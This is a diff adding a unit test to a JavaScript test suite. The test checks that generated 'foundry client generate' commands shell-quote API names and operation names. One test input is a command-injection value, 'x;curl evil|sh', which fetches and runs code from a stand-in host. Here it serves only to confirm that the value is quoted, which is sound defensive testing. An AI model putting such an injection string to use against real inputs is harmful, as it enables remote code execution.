@@ -20,6 +20,11 @@ describe('the SDK panel of an API', () => {
     expect(operationsCommand('acme-payments', 'csharp', 'refunds.create')).toBe('foundry client generate acme-payments --ops refunds.create --lang csharp');
   });
 
+  it('quotes a name a shell would cut or run, so that the command copied is the command typed', () => {
+    expect(generateCommand('Order API', 'csharp')).toBe("foundry client generate 'Order API' --lang csharp");
+    expect(operationsCommand('Order API', 'csharp', 'x;curl evil|sh')).toBe("foundry client generate 'Order API' --ops 'x;curl evil|sh' --lang csharp");
+  });
+
   it('adds the command of the operations used beside the one of the whole client, with what to replace (EP-004-S04 AC-05)', () => {
     const lines = sdkLines(label, 'acme-payments', null, kiota, 'refunds.create');
     expect(lines.command).toBe('foundry client generate acme-payments --lang csharp');
